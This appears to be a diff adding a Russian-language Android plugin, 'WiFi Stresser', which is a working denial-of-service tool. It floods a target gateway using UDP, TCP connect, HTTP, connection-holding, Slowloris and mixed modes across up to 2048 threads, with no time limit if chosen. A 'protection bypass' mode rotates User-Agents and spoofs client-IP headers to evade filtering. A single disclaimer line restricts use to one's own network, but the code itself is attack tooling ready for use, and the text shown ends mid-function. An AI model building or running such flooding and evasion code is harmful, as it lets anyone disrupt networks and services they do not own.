@@ -1,0 +1,1077 @@
+# wifi_stresser.dolphyplugin
+__id__ = "wifi_stresser"
+__name__ = "WiFi Stresser"
+__version__ = "2.8.0"
+__author__ = "ErrorPromts"
+__description__ = "Аудит устойчивости и стресс-тестирование Wi-Fi шлюза с обходом защиты"
+__icon__ = "rounded:wifi_off"
+__library__ = False
+__design_library__ = False
+__dependencies__ = []
+__permissions__ = ["internet"]
+
+import threading
+import socket
+import time
+import random
+import json
+
+
+# Пул User-Agent для обхода сигнатурных фильтров
+USER_AGENTS = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Mobile/15E148 Safari/604.1",
+    "Mozilla/5.0 (Linux; Android 14; SM-S918B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Mobile Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Safari/605.1.15",
+    "Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:129.0) Gecko/20100101 Firefox/129.0"
+]
+
+
+class WiFiStresser(BasePlugin):
+    def on_plugin_load(self):
+        self.add_module(
+            title="WiFi Stresser",
+            description="UDP / CONNECT / HTTP / Hold / Slowloris / Mixed / L2",
+            icon="wifi_off",
+            screen="main",
+            section="PLUGINS"
+        )
+
+        self.api.registerSettings(
+            "WiFi Stresser",
+            json.dumps([
+                {"type": "slider", "key": "threads", "title": "Потоки",
+                 "min": 16, "max": 2048, "default": 256, "steps": 2032},
+                {"type": "switch", "key": "throttle_ignore",
+                 "title": "Игнорировать троттлинг",
+                 "subtitle": "Не снижать частоту отправки при нагреве",
+                 "default": False}
+            ]),
+            10
+        )
+
+        # Состояние выполнения
+        self.running = False
+        self.stop_flag = False
+        self.threads = []
+        self.sockets = []
+        self.sockets_lock = threading.Lock()
+        self.stats_lock = threading.Lock()
+        self.stats = {"http": 0, "connect": 0, "hold": 0, "udp": 0, "l2": 0}
+
+        # Метрики скорости, времени и диагностики
+        self.pps = 0
+        self.time_left = 0
+        self.ping_status = "Нажмите «Проверить» для теста связи"
+        self._is_pinging = False
+
+        # Журнал логов
+        self.logs = []
+        self.logs_lock = threading.Lock()
+
+        # Параметры по умолчанию
+        self.gateway = self.get_setting("gateway", "")
+        self.port = int(self.get_setting("port", 80))
+        self.threads_count = int(self.get_setting("threads", 256))
+        self.duration = int(self.get_setting("duration", 60))
+        self.method = self.get_setting("method", "UDP")
+        self.throttle_ignore = bool(self.get_setting("throttle_ignore", False))
+        self.bypass_mode = bool(self.get_setting("bypass_mode", True))
+
+        # Настройки для Mixed
+        self.mixed_udp = self.get_setting("mixed_udp", True)
+        self.mixed_connect = self.get_setting("mixed_connect", True)
+        self.mixed_http = self.get_setting("mixed_http", True)
+        self.mixed_hold = self.get_setting("mixed_hold", True)
+        self.mixed_slowloris = self.get_setting("mixed_slowloris", True)
+        self.mixed_l2 = self.get_setting("mixed_l2", True)
+
+        self._init_auto_gateway()
+
+    # ------------------- Логирование и UI -------------------
+
+    def _log(self, text, level="INFO"):
+        icons = {"INFO": "ℹ️", "WARN": "⚠️", "ERR": "❌", "OK": "✅"}
+        prefix = icons.get(level, "🔹")
+        timestamp = time.strftime("%H:%M:%S")
+        entry = f"[{timestamp}] {prefix} {text}"
+
+        with self.logs_lock:
+            self.logs.append(entry)
+            if len(self.logs) > 40:
+                self.logs.pop(0)
+
+    def _clear_logs(self):
+        with self.logs_lock:
+            self.logs.clear()
+        self.refresh()
+
+    def _record_error(self, method_name, error):
+        err_str = str(error)
+        err_type = type(error).__name__
+
+        if "ECONNREFUSED" in err_str or "Connection refused" in err_str:
+            detail = f"{method_name}: Порт закрыт / сброшен роутером (RST)"
+        elif "ETIMEDOUT" in err_str or "timed out" in err_str:
+            detail = f"{method_name}: Таймаут (шлюз перегружен)"
+        elif "ENETUNREACH" in err_str or "Network is unreachable" in err_str:
+            detail = f"{method_name}: Сеть недоступна (Wi-Fi потерян)"
+        elif "EMFILE" in err_str or "Too many open files" in err_str:
+            detail = f"{method_name}: Лимит дескрипторов ОС! Снизьте потоки"
+        elif "EPIPE" in err_str or "Broken pipe" in err_str:
+            detail = f"{method_name}: Соединение разорвано шлюзом"
+        else:
+            detail = f"{method_name}: {err_type} ({err_str[:40]})"
+
+        self._log(detail, "ERR")
+
+    def _ui_and_timer_loop(self):
+        last_total = 0
+        last_time = time.time()
+        timer_accumulator = 0.0
+
+        while self.running and not self.stop_flag:
+            time.sleep(0.4)
+            now = time.time()
+            dt = now - last_time
+            last_time = now
+
+            with self.stats_lock:
+                current_total = sum(self.stats.values())
+            if dt > 0:
+                self.pps = int((current_total - last_total) / dt)
+                last_total = current_total
+
+            if self.duration > 0:
+                timer_accumulator += dt
+                if timer_accumulator >= 1.0:
+                    dec = int(timer_accumulator)
+                    self.time_left = max(0, self.time_left - dec)
+                    timer_accumulator -= dec
+
+                    if self.time_left <= 0:
+                        threading.Thread(target=self._stop_stress, daemon=True).start()
+                        break
+
+            self.refresh()
+
+    # ------------------- Проверка привилегий (Динамическая) -------------------
+
+    @property
+    def has_root(self):
+        try:
+            res = str(self.root("id"))
+            return ("uid=0(" in res) or res.strip().startswith("uid=0")
+        except Exception:
+            return False
+
+    @property
+    def has_shizuku(self):
+        try:
+            res = str(self.shizuku("id"))
+            if ("uid=" in res or "shell" in res) and not ("denied" in res.lower() or "error" in res.lower()):
+                return True
+            res2 = str(self.shizuku("echo 1"))
+            return "1" in res2
+        except Exception:
+            return False
+
+    # ------------------- Wi-Fi и Сеть -------------------
+
+    def _get_wifi_info(self):
+        ssid = None
+        ip = None
+        try:
+            device_info = self.api.getDevice()
+            if device_info:
+                data = json.loads(device_info) if isinstance(device_info, str) else device_info
+                wifi = data.get("wifi", {}) or data.get("network", {}).get("wifi", {})
+                ssid = wifi.get("ssid") or wifi.get("name") or wifi.get("SSID")
+                ip = wifi.get("ip") or wifi.get("IP") or wifi.get("address")
+                if not ssid or ssid in ["<unknown ssid>", "0x", ""]:
+                    conn = data.get("connection", {})
+                    ssid = conn.get("ssid") or conn.get("name")
+                    ip = ip or conn.get("ip") or conn.get("address")
+        except Exception:
+            pass
+
+        if not ip or ip == "—":
+            try:
+                s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                s.settimeout(0.4)
+                s.connect(("8.8.8.8", 80))
+                ip = s.getsockname()[0]
+                s.close()
+            except Exception:
+                ip = None
+
+        if not ssid or ssid in ["<unknown ssid>", "0x", ""]:
+            if ip and ip != "127.0.0.1":
+                ssid = "Подключено (Wi-Fi/LAN)"
+            else:
+                ssid = "Не подключён"
+
+        return ssid, ip or "—"
+
+    def _init_auto_gateway(self):
+        _, ip = self._get_wifi_info()
+        if ip and ip != "—" and "." in ip:
+            octets = ip.split(".")
+            octets[-1] = "1"
+            detected_gw = ".".join(octets)
+            if not self.gateway or self.gateway in ["192.168.1.1", "127.0.0.1"]:
+                self.gateway = detected_gw
+                self.set_setting("gateway", self.gateway)
+        else:
+            if not self.gateway:
+                self.gateway = "192.168.1.1"
+
+    def _auto_detect_gateway(self):
+        _, ip = self._get_wifi_info()
+        if ip and ip != "—" and "." in ip:
+            octets = ip.split(".")
+            octets[-1] = "1"
+            self.gateway = ".".join(octets)
+            self.set_setting("gateway", self.gateway)
+            self._log(f"Шлюз автоопределён: {self.gateway}", "OK")
+            self.refresh()
+            self.toast(f"🎯 Шлюз: {self.gateway}")
+        else:
+            self.toast("❌ Не удалось определить IP подсети")
+
+    def _test_gateway_reachability(self):
+        if self._is_pinging:
+            return
+        self._is_pinging = True
+        self.ping_status = "⏳ Проверка связи..."
+        self.refresh()
+        threading.Thread(target=self._async_ping_worker, daemon=True).start()
+
+    def _async_ping_worker(self):
+        target_host = self.gateway.strip()
+        target_port = self.port
+        self._log(f"Проверка связи с {target_host}:{target_port}...", "INFO")
+
+        try:
+            t0 = time.time()
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(1.2)
+            s.connect((target_host, target_port))
+            s.close()
+            ms = round((time.time() - t0) * 1000, 1)
+            msg = f"Шлюз отвечает · {ms} ms (порт {target_port} открыт)"
+            self.ping_status = f"✅ {msg}"
+            self._log(msg, "OK")
+        except Exception as e:
+            try:
+                t0 = time.time()
+                s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                s.settimeout(1.0)
+                s.connect((target_host, 53))
+                s.close()
+                ms = round((time.time() - t0) * 1000, 1)
+                self.ping_status = f"⚠️ Шлюз в сети ({ms} ms), но порт {target_port} закрыт/фильтруется"
+                self._log(f"Порт {target_port} закрыт/фильтруется ({type(e).__name__})", "WARN")
+            except Exception as e2:
+                self.ping_status = f"❌ Нет ответа от {target_host}"
+                self._log(f"Хост {target_host} недоступен: {e2}", "ERR")
+        finally:
+            self._is_pinging = False
+            self.refresh()
+
+    def _get_mixed_methods(self):
+        methods = []
+        if self.mixed_udp:
+            methods.append(self._udp_once)
+        if self.mixed_connect:
+            methods.append(self._connect_once)
+        if self.mixed_http:
+            methods.append(self._http_once)
+        if self.mixed_hold:
+            methods.append(self._hold_once)
+        if self.mixed_slowloris:
+            methods.append(self._slowloris_once)
+        if self.mixed_l2 and (self.has_root or self.has_shizuku):
+            methods.append(self._l2_once)
+        return methods
+
+    def on_setting_changed(self, payload):
+        key = payload.get("key")
+        value = payload.get("value")
+        if key == "threads":
+            self.threads_count = int(value)
+            self.set_setting("threads", self.threads_count)
+        elif key == "throttle_ignore":
+            self.throttle_ignore = bool(value)
+            self.set_setting("throttle_ignore", self.throttle_ignore)
+        self.refresh()
+
+    # ------------------- Главный экран UI -------------------
+
+    def screen_main(self, ui, api, state):
+        ssid, ip = self._get_wifi_info()
+        is_shizuku = self.has_shizuku
+        is_root = self.has_root
+        l2_available = is_root or is_shizuku
+        log_content = "\n".join(self.logs[-7:]) if self.logs else "Событий нет. Нажмите «Проверить» или запустите тест."
+
+        mode_cards = [
+            ui.text("Режим стресс-теста", "titleMedium"),
+            ui.row([
+                self._method_chip(ui, "UDP", True),
+                self._method_chip(ui, "CONNECT", True),
+                self._method_chip(ui, "HTTP", True),
+                self._method_chip(ui, "Hold", True),
+            ], spacing=6, fill_max_width=True),
+            ui.row([
+                self._method_chip(ui, "Slowloris", True),
+                self._method_chip(ui, "Mixed", True),
+                self._method_chip(ui, "L2 (Root)", l2_available)
+            ], spacing=6, fill_max_width=True)
+        ]
+
+        if self.method == "Mixed":
+            mode_cards.append(
+                ui.button(
+                    "⚙️ Настроить связку (Mixed)",
+                    on_click=self._open_mixed_settings,
+                    style="outlined",
+                    fill_max_width=True
+                )
+            )
+
+        time_progress = 0.0
+        if self.running and self.duration > 0:
+            time_progress = max(0.0, min(1.0, (self.duration - self.time_left) / float(self.duration)))
+
+        if self.running:
+            timer_text = "⏳ Работает: ∞ Бесконечно" if self.duration == 0 else f"⏳ Осталось: {self.time_left} сек (из {self.duration}с)"
+        else:
+            timer_text = f"⏱️ Длительность: {'∞ Бесконечно' if self.duration == 0 else str(self.duration) + ' сек'}"
+
+        children = [
+            # 1. Сеть и привилегии
+            ui.card([
+                ui.row([
+                    ui.text(f"📶 {ssid}", "titleMedium"),
+                    ui.text(f"IP: {ip}", "bodyMedium")
+                ], fill_max_width=True, spacing=12),
+                ui.row([
+                    ui.text(f"Shizuku: {'✅ Доступен' if is_shizuku else '❌ Не активен'}", "bodySmall"),
+                    ui.text(f"· Root: {'✅ Есть' if is_root else '❌ Нет'}", "bodySmall")
+                ], spacing=8)
+            ]),
+
+            # 2. Диагностика
+            ui.card([
+                ui.row([
+                    ui.text("🔍 Доступность цели", "titleSmall"),
+                    ui.button("Проверить", on_click=self._test_gateway_reachability, style="text")
+                ], fill_max_width=True),
+                ui.text(self.ping_status, "bodySmall")
+            ]),
+
+            # 3. Выбор метода
+            ui.card(mode_cards),
+
+            # 4. Параметры цели, времени и обхода
+            ui.card([
+                ui.row([
+                    ui.text("Параметры цели и времени", "titleMedium"),
+                    ui.button("🎯 Авто-IP", on_click=self._auto_detect_gateway, style="outlined")
+                ], fill_max_width=True),
+                ui.text_field(
+                    value=self.gateway,
+                    on_change=lambda v: self._set_gateway(v),
+                    label="Шлюз (IP роутера)",
+                    single_line=True
+                ),
+                ui.row([
+                    ui.text_field(
+                        value=str(self.port),
+                        on_change=lambda v: self._set_port(v),
+                        label="Порт (1-65535)",
+                        single_line=True
+                    ),
+                    ui.text_field(
+                        value=str(self.duration),
+                        on_change=lambda v: self._set_duration(v),
+                        label="Свое время (сек)",
+                        single_line=True
+                    )
+                ], spacing=8, fill_max_width=True),
+                ui.text("Быстрый выбор времени:", "bodySmall"),
+                ui.row([
+                    self._duration_chip(ui, 15, "15с"),
+                    self._duration_chip(ui, 30, "30с"),
+                    self._duration_chip(ui, 60, "60с"),
+                ], spacing=6, fill_max_width=True),
+                ui.row([
+                    self._duration_chip(ui, 120, "2 мин"),
+                    self._duration_chip(ui, 300, "5 мин"),
+                    self._duration_chip(ui, 0, "∞ Без лимита"),
+                ], spacing=6, fill_max_width=True),
+                ui.slider(
+                    value=float(self.threads_count),
+                    on_change=lambda v: self._set_threads(int(v)),
+                    minimum=16,
+                    maximum=2048,
+                    title=f"Потоки: {self.threads_count}",
+                    steps=2032
+                ),
+                ui.switch(
+                    checked=self.bypass_mode,
+                    on_change=lambda v: self._set_bypass_mode(v),
+                    title="🛡️ Режим обхода WAF/Защиты",
+                    subtitle="Ротация User-Agent, спуфинг IP и обход кеша"
+                ),
+                ui.switch(
+                    checked=self.throttle_ignore,
+                    on_change=lambda v: self._set_throttle(v),
+                    title="Игнорировать троттлинг",
+                    subtitle="Максимальная производительность без микропауз"
+                )
+            ]),
+
+            # 5. Кнопка управления
+            ui.card([
+                ui.button(
+                    "🚀 Запустить stress" if not self.running else "⏹ Остановить",
+                    on_click=self._toggle_stress,
+                    style="filled" if not self.running else "error",
+                    fill_max_width=True
+                )
+            ]),
+
+            # 6. Живая статистика и PPS
+            ui.card([
+                ui.row([
+                    ui.text("📊 Статистика", "titleSmall"),
+                    ui.text(f"⚡ {self.pps:,} пак/с".replace(",", " "), "titleSmall")
+                ], fill_max_width=True),
+                ui.text(
+                    f"HTTP {self.stats['http']} · CON {self.stats['connect']} · "
+                    f"HOLD {self.stats['hold']} · UDP {self.stats['udp']} · L2 {self.stats['l2']}",
+                    "bodySmall"
+                ),
+                ui.text(timer_text, "bodyMedium"),
+                ui.linear_progress(progress=time_progress if (self.running and self.duration > 0) else (1.0 if self.running else 0.0)),
+                ui.text(
+                    f"Активно: {self.method} ({len(self.threads)} потоков)"
+                    if self.running else "Статус: Ожидание запуска",
+                    "bodySmall"
+                )
+            ]),
+
+            # 7. Журнал событий
+            ui.card([
+                ui.row([
+                    ui.text("📋 Журнал событий", "titleSmall"),
+                    ui.button("Очистить", on_click=self._clear_logs, style="text")
+                ], fill_max_width=True),
+                ui.text(log_content, "bodySmall")
+            ]),
+
+            # 8. Дисклеймер
+            ui.card([
+                ui.text(
+                    "⚠️ Инструмент предназначен исключительно для аудита устойчивости собственных локальных сетей.",
+                    "bodySmall"
+                )
+            ])
+        ]
+
+        return ui.scaffold(
+            title="WiFi Stresser",
+            content=ui.column(children, padding=16, spacing=12)
+        )
+
+    def _method_chip(self, ui, method, available):
+        return ui.chip(
+            method,
+            selected=(self.method == method),
+            on_click=lambda: self._set_method(method) if available else None
+        )
+
+    def _duration_chip(self, ui, duration_val, label):
+        return ui.chip(
+            label,
+            selected=(self.duration == duration_val),
+            on_click=lambda: self._set_duration(duration_val)
+        )
+
+    # ------------------- Экран настройки Mixed -------------------
+
+    def screen_mixed_settings(self, ui, api, state):
+        l2_available = self.has_root or self.has_shizuku
+
+        children = [
+            ui.card([
+                ui.text("Конфигурация связки (Mixed)", "titleMedium"),
+                ui.text("Воркеры будут чередовать активные векторы атак", "bodySmall"),
+            ]),
+            ui.card([
+                ui.switch(
+                    checked=self.mixed_udp,
+                    on_change=lambda v: self._set_mixed_setting("mixed_udp", v),
+                    title="UDP Multi-Socket",
+                    subtitle="Флуд DNS / SSDP / Junk пакетами"
+                ),
+                ui.switch(
+                    checked=self.mixed_connect,
+                    on_change=lambda v: self._set_mixed_setting("mixed_connect", v),
+                    title="TCP Connect Flood",
+                    subtitle="Забивание таблицы соединений NAT"
+                ),
+                ui.switch(
+                    checked=self.mixed_http,
+                    on_change=lambda v: self._set_mixed_setting("mixed_http", v),
+                    title="HTTP Flood",
+                    subtitle="Сырой скоростной HTTP флуд"
+                ),
+                ui.switch(
+                    checked=self.mixed_hold,
+                    on_change=lambda v: self._set_mixed_setting("mixed_hold", v),
+                    title="TCP Hold",
+                    subtitle="Удержание открытых сокетов шлюза"
+                ),
+                ui.switch(
+                    checked=self.mixed_slowloris,
+                    on_change=lambda v: self._set_mixed_setting("mixed_slowloris", v),
+                    title="Slowloris",
+                    subtitle="Медленная передача L7 заголовков"
+                ),
+                ui.switch(
+                    checked=self.mixed_l2 and l2_available,
+                    on_change=lambda v: self._set_mixed_setting("mixed_l2", v) if l2_available else None,
+                    title="L2 Wi-Fi Scan (Root/Shizuku)",
+                    subtitle="Нагрузка на радиомодуль шлюза",
+                    enabled=l2_available
+                )
+            ]),
+            ui.card([
+                ui.button(
+                    "Сохранить и вернуться",
+                    on_click=lambda: self.navigate("main"),
+                    style="filled",
+                    fill_max_width=True
+                )
+            ]),
+            ui.card([
+                ui.text(f"✅ Выбрано методов: {len(self._get_mixed_methods())}", "bodyMedium")
+            ])
+        ]
+
+        return ui.scaffold(
+            title="Настройка Mixed",
+            content=ui.column(children, padding=16, spacing=12)
+        )
+
+    def _open_mixed_settings(self):
+        self.navigate("mixed_settings")
+
+    def _set_mixed_setting(self, key, value):
+        val = bool(value)
+        if key == "mixed_udp":
+            self.mixed_udp = val
+        elif key == "mixed_connect":
+            self.mixed_connect = val
+        elif key == "mixed_http":
+            self.mixed_http = val
+        elif key == "mixed_hold":
+            self.mixed_hold = val
+        elif key == "mixed_slowloris":
+            self.mixed_slowloris = val
+        elif key == "mixed_l2":
+            self.mixed_l2 = val
+        else:
+            return
+        self.set_setting(key, val)
+        self.refresh()
+
+    # ------------------- Обработчики настроек -------------------
+
+    def _set_method(self, method):
+        if method == "L2 (Root)" and not (self.has_root or self.has_shizuku):
+            self.toast("❌ Для этого метода нужен Root или Shizuku!")
+            return
+        self.method = method
+        self.set_setting("method", method)
+        self.refresh()
+
+    def _set_gateway(self, value):
+        self.gateway = value.strip()
+        self.set_setting("gateway", self.gateway)
+
+    def _set_port(self, value):
+        try:
+            p = int(value)
+            if 1 <= p <= 65535:
+                self.port = p
+                self.set_setting("port", self.port)
+        except Exception:
+            pass
+
+    def _set_threads(self, value):
+        self.threads_count = max(16, min(2048, int(value)))
+        self.set_setting("threads", self.threads_count)
+        self.refresh()
+
+    def _set_duration(self, value):
+        try:
+            d = int(value)
+            if d >= 0:
+                self.duration = d
+                self.set_setting("duration", self.duration)
+                self.refresh()
+        except Exception:
+            pass
+
+    def _set_throttle(self, value):
+        self.throttle_ignore = bool(value)
+        self.set_setting("throttle_ignore", self.throttle_ignore)
+        self.refresh()
+
+    def _set_bypass_mode(self, value):
+        self.bypass_mode = bool(value)
+        self.set_setting("bypass_mode", self.bypass_mode)
+        self.refresh()
+
+    # ------------------- Генераторы заголовков обхода -------------------
+
+    def _get_evasion_headers(self):
+        """Генерация спуф-заголовков для обхода фаервола роутера"""
+        if not self.bypass_mode:
+            return (
+                b"User-Agent: Mozilla/5.0\r\n"
+                b"Connection: close\r\n\r\n"
+            )
+
+        fake_ip = f"192.168.1.{random.randint(2, 254)}"
+        ua = random.choice(USER_AGENTS)
+        return (
+            f"User-Agent: {ua}\r\n"
+            f"X-Forwarded-For: {fake_ip}\r\n"
+            f"Client-IP: {fake_ip}\r\n"
+            f"X-Real-IP: {fake_ip}\r\n"
+            f"Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8\r\n"
+            f"Accept-Language: ru-RU,ru;q=0.9,en-US;q=0.8\r\n"
+            f"Cache-Control: no-cache\r\n"
+            f"Pragma: no-cache\r\n"
+            f"Connection: close\r\n\r\n"
+        ).encode()
+
+    # ------------------- Запуск и управление -------------------
+
+    def _toggle_stress(self):
+        if self.running:
+            self._stop_stress()
+        else:
+            self._start_stress()
+
+    def _start_stress(self):
+        if self.running:
+            return
+
+        if self.method == "L2 (Root)" and not (self.has_root or self.has_shizuku):
+            self.toast("❌ Для L2 нужен Root или Shizuku!")
+            self._log("L2 отклонён: нет прав", "ERR")
+            return
+
+        if self.method == "Mixed" and len(self._get_mixed_methods()) == 0:
+            self.toast("❌ Выберите хотя бы одну атаку в Mixed!")
+            self._log("Mixed отменён: методы не выбраны", "WARN")
+            return
+
+        self.running = True
+        self.stop_flag = False
+        self.time_left = self.duration
+        self.pps = 0
+        with self.stats_lock:
+            self.stats = {"http": 0, "connect": 0, "hold": 0, "udp": 0, "l2": 0}
+        self.threads = []
+        self.sockets = []
+
+        dur_str = f"{self.duration} сек" if self.duration > 0 else "∞ (бесконечно)"
+        bypass_str = " [🛡️ Bypass ON]" if self.bypass_mode else ""
+        self._log(f"▶️ Старт {self.method}{bypass_str} ({self.threads_count} потоков, {dur_str}) на {self.gateway}:{self.port}", "OK")
+
+        threading.Thread(target=self._ui_and_timer_loop, daemon=True).start()
+
+        method_map = {
+            "UDP": self._udp_worker,
+            "CONNECT": self._connect_worker,
+            "HTTP": self._http_worker,
+            "Hold": self._hold_worker,
+            "Slowloris": self._slowloris_worker,
+            "Mixed": self._mixed_worker,
+            "L2 (Root)": self._l2_worker
+        }
+        worker = method_map.get(self.method, self._udp_worker)
+
+        for i in range(self.threads_count):
+            if self.stop_flag:
+                break
+            try:
+                t = threading.Thread(target=worker, args=(i,), daemon=True)
+                t.start()
+                self.threads.append(t)
+            except Exception as e:
+                self._record_error("ThreadSpawn", e)
+                break
+            if i % 30 == 0:
+                time.sleep(0.002)
+
+        self.refresh()
+        self.toast(f"✅ Запущен {self.method} ({len(self.threads)} потоков)")
+
+    def _stop_stress(self):
+        if not self.running and not self.stop_flag:
+            return
+        self.stop_flag = True
+        self.running = False
+        self.pps = 0
+        self._log(f"⏹ Остановка... Итог: {self.stats}", "INFO")
+
+        def cleanup_worker():
+            with self.sockets_lock:
+                for sock in list(self.sockets):
+                    try:
+                        sock.close()
+                    except Exception:
+                        pass
+                self.sockets.clear()
+            self.threads.clear()
+            self._log("Все ресурсы освобождены", "OK")
+            self.refresh()
+
+        threading.Thread(target=cleanup_worker, daemon=True).start()
+        self.refresh()
+        self.toast("⏹ Остановлено")
+
+    # ------------------- Скоростные воркеры атак -------------------
+
+    def _udp_worker(self, idx):
+        target = (self.gateway, self.port)
+        dns = b"\x00\x00\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x03www\x07example\x03com\x00\x00\x01\x00\x01"
+        ssdp = b"M-SEARCH * HTTP/1.1\r\nHOST: 239.255.255.250:1900\r\nMAN: \"ssdp:discover\"\r\nMX: 1\r\nST: ssdp:all\r\n\r\n"
+        junk = b"A" * 1024
+
+        sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        with self.sockets_lock:
+            self.sockets.append(sock)
+
+        local_sent = 0
+        while not self.stop_flag:
+            try:
+                for _ in range(50):
+                    if self.bypass_mode:
+                        # Рандомизация размера и полезной нагрузки
+                        pkt = random.choice([dns, ssdp, junk, random.randbytes(random.randint(128, 1200))])
+                    else:
+                        pkt = random.choice([dns, ssdp, junk])
+
+                    sock.sendto(pkt, target)
+                    local_sent += 1
+
+                with self.stats_lock:
+                    self.stats["udp"] += local_sent
+                local_sent = 0
+
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error("UDP", e)
+                break
+
+        if local_sent > 0:
+            with self.stats_lock:
+                self.stats["udp"] += local_sent
+
+        try:
+            sock.close()
+        except Exception:
+            pass
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _connect_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.6)
+                sock.connect(target)
+                headers = self._get_evasion_headers()
+                sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n" + headers)
+                with self.stats_lock:
+                    self.stats["connect"] += 1
+                if not self.throttle_ignore:
+                    time.sleep(0.001)
+            except Exception as e:
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error("CONNECT", e)
+            finally:
+                if sock:
+                    try:
+                        sock.close()
+                    except Exception:
+                        pass
+
+    def _http_worker(self, idx):
+        target = (self.gateway, self.port)
+        host_b = self.gateway.encode()
+
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(0.6)
+                sock.connect(target)
+
+                path = f"/?_nocache={random.randint(10000, 99999)}" if self.bypass_mode else "/"
+                headers = self._get_evasion_headers()
+
+                req = (
+                    f"GET {path} HTTP/1.1\r\n".encode() +
+                    b"Host: " + host_b + b"\r\n" +
+                    headers
+                )
+
+                sock.sendall(req)
+                with self.stats_lock:
+                    self.stats["http"] += 1
+                if not self.throttle_ignore:
+                    time.sleep(0.001)
+            except Exception as e:
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error("HTTP", e)
+            finally:
+                if sock:
+                    try:
+                        sock.close()
+                    except Exception:
+                        pass
+
+    def _hold_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(1.0)
+                sock.connect(target)
+                sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
+                for _ in range(5):
+                    if self.stop_flag:
+                        break
+                    sock.send(f"X-keep-{random.randint(1, 999)}: 1\r\n".encode())
+                    time.sleep(0.4)
+                with self.stats_lock:
+                    self.stats["hold"] += 1
+                if not self.throttle_ignore:
+                    time.sleep(0.001)
+            except Exception as e:
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error("Hold", e)
+            finally:
+                if sock:
+                    try:
+                        sock.close()
+                    except Exception:
+                        pass
+
+    def _slowloris_worker(self, idx):
+        target = (self.gateway, self.port)
+        while not self.stop_flag:
+            sock = None
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(1.5)
+                sock.connect(target)
+                sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
+                for _ in range(8):
+                    if self.stop_flag:
+                        break
+                    hdr = f"X-a-{random.randint(1,999)}: {random.randint(1,999)}\r\n".encode()
+                    sock.send(hdr)
+                    time.sleep(random.uniform(0.3, 0.7))
+                with self.stats_lock:
+                    self.stats["hold"] += 1
+            except Exception as e:
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error("Slowloris", e)
+            finally:
+                if sock:
+                    try:
+                        sock.close()
+                    except Exception:
+                        pass
+
+    # ------------------- Mixed -------------------
+
+    def _mixed_worker(self, idx):
+        methods = self._get_mixed_methods()
+        if not methods:
+            return
+
+        while not self.stop_flag:
+            m = random.choice(methods)
+            m(idx)
+            time.sleep(0.005)
+
+    def _udp_once(self, idx):
+        sock = None
+        try:
+            target = (self.gateway, self.port)
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            pkt = random.randbytes(random.randint(256, 1024)) if self.bypass_mode else (b"A" * 1024)
+            sock.sendto(pkt, target)
+            with self.stats_lock:
+                self.stats["udp"] += 1
+        except Exception as e:
+            if idx == 0 and random.random() < 0.05:
+                self._record_error("UDP (Mixed)", e)
+        finally:
+            if sock:
+                try:
+                    sock.close()
+                except Exception:
+                    pass
+
+    def _connect_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.5)
+            sock.connect((self.gateway, self.port))
+            headers = self._get_evasion_headers()
+            sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n" + headers)
+            with self.stats_lock:
+                self.stats["connect"] += 1
+        except Exception as e:
+            if idx == 0 and random.random() < 0.05:
+                self._record_error("CONNECT (Mixed)", e)
+        finally:
+            if sock:
+                try:
+                    sock.close()
+                except Exception:
+                    pass
+
+    def _http_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.5)
+            sock.connect((self.gateway, self.port))
+            path = f"/?_nocache={random.randint(1000, 9999)}" if self.bypass_mode else "/"
+            headers = self._get_evasion_headers()
+            req = f"GET {path} HTTP/1.1\r\nHost: {self.gateway}\r\n".encode() + headers
+            sock.sendall(req)
+            with self.stats_lock:
+                self.stats["http"] += 1
+        except Exception as e:
+            if idx == 0 and random.random() < 0.05:
+                self._record_error("HTTP (Mixed)", e)
+        finally:
+            if sock:
+                try:
+                    sock.close()
+                except Exception:
+                    pass
+
+    def _hold_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(0.8)
+            sock.connect((self.gateway, self.port))
+            sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
